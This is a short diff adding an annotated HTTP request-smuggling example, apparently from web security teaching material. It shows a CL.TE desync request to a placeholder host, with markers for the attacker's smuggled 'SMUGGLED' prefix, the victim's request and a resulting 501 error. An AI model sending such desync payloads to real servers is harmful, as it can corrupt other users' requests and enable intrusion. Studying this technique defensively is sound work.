@@ -1,0 +1,11 @@
+{[!!!attacker!!!]POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 13[!!!hidden - overridden by TE!!!]
+Transfer-Encoding: chunked[!!!visible - supported - overrides CL!!!]
+
+0
+
+}[!!!response 1 here!!!]{[!!!attacker!!!]SMUGGLED[!!!victim!!!]GET / HTTP/1.1
+Host: blah
+
+}[!!!response 2 here - 501 error!!!]{
